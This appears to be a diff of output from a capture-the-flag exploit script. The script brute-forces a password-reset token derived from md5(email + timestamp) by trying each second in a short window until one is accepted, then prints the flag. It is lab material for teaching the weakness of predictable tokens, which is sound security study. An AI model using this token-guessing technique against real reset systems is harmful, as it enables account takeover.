@@ -1,8 +1,8 @@
 [*] Learn the token format from our own account (in a real CTF: register, request a reset, look at the emailed link). Here the source tells us md5(email + int(time))
     request: {'message': 'If the account exists, a reset link was emailed.'}
-[*] Server time is within [1797055785, 1797055789] - try each second
-    ts=1797055785 token=0e1de34ee1d4... -> 400
-    ts=1797055786 token=203aaab6c5eb... -> 400
-    ts=1797055787 token=ca7ad68678e6... -> 200
+[*] Server time is within [1797092513, 1797092517] - try each second
+    ts=1797092513 token=41e30ee9071a... -> 400
+    ts=1797092514 token=0c112ca6d870... -> 400
+    ts=1797092515 token=16a140d49df7... -> 200
     login: {'flag': 'FLAG{time_is_not_a_secret}'}
 [+] FLAG: FLAG{time_is_not_a_secret}
